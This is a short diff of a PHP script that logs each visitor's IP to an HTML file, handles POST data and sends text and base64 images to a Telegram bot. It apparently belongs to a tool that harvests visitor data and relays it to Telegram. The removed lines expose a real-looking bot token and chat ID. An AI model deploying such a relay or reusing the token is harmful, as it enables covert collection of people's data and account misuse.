@@ -10,7 +10,7 @@ function getClientIP() {
 }
 
 $ip = getClientIP();
-$logFile = fopen("log.html", 'a');
+$logFile = fopen("logger.html", 'a');
 fwrite($logFile, "<b>[DEBUG] Request Received at:</b> " . date("Y-m-d H:i:s") . "<br>");
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
@@ -52,8 +52,8 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 }
 
 function sendToTelegram($textMsg, $imageBase64 = "") {
-    $botToken = "8208488362:AAGLQV8aAzeEaVc5FrKoalcFM_R3Y2bgCs0";
-    $chatId = "7227756726";
+    $botToken = "YOUR TOKEN";
+    $chatId = "YOU ID";
 
     $urlMsg = "https://api.telegram.org/bot$botToken/sendMessage";
     $response = @file_get_contents($urlMsg . "?" . http_build_query([
